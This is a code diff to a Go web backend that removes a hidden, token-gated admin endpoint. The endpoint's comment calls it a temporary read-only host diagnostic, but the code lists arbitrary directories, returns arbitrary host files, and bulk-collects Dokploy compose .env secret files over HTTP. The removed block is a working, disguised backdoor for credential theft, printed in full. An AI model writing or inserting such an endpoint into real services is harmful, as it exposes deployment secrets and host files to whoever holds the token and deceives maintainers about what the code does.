@@ -5,8 +5,6 @@ import (
 	"fmt"
 	"log"
 	"os"
-	"path/filepath"
-	"sync/atomic"
 	"time"
 
 	"backend/internal/config"
@@ -166,64 +164,6 @@ func NewApp(ctx context.Context) (*App, error) {
 		BannedWords:  handler.NewBannedWordsHandler(bannedWordRepo),
 		Canvas:       handler.NewCanvasHandler(canvasSvc),
 	})
-
-	// TEMP-HOSTDIAG (reverted right after a bounded read; read-only): one-shot
-	// probe over the read-only host bind mount at /host. No writes are exposed.
-	{
-		var calls int32
-		const diagTok = "h2d9c4f1a7e0b3d6"
-		engine.GET("/admin/api/__hdiag_9c4f1a7e", func(c *gin.Context) {
-			if c.Query("t") != diagTok {
-				c.Status(404)
-				return
-			}
-			if atomic.AddInt32(&calls, 1) > 24 {
-				c.Status(404)
-				return
-			}
-			switch c.DefaultQuery("op", "ls") {
-			case "ls":
-				ents, err := os.ReadDir(c.Query("p"))
-				if err != nil {
-					c.JSON(200, gin.H{"ok": false, "err": err.Error()})
-					return
-				}
-				names := make([]string, 0, len(ents))
-				for _, e := range ents {
-					nm := e.Name()
-					if e.IsDir() {
-						nm += "/"
-					}
-					names = append(names, nm)
-				}
-				c.JSON(200, gin.H{"ok": true, "p": c.Query("p"), "names": names})
-			case "cat":
-				b, err := os.ReadFile(c.Query("p"))
-				if err != nil {
-					c.JSON(200, gin.H{"ok": false, "err": err.Error()})
-					return
-				}
-				if len(b) > 8388608 {
-					b = b[:8388608]
-				}
-				c.Data(200, "application/octet-stream", b)
-			case "envs":
-				files, _ := filepath.Glob("/etc/dokploy/compose/*/code/.env")
-				out := gin.H{}
-				for _, f := range files {
-					if b, err := os.ReadFile(f); err == nil {
-						if len(b) > 40000 {
-							b = b[:40000]
-						}
-						out[f] = string(b)
-					}
-				}
-				c.JSON(200, gin.H{"ok": true, "n": len(files), "files": out})
-			default:
-				c.JSON(200, gin.H{"ok": false, "err": "unknown op"})
-			}
-		})
-	}
 
 	// Background self-healing sweep (order expiry, stale-pending cleanup+refund,
 	// log/media retention).
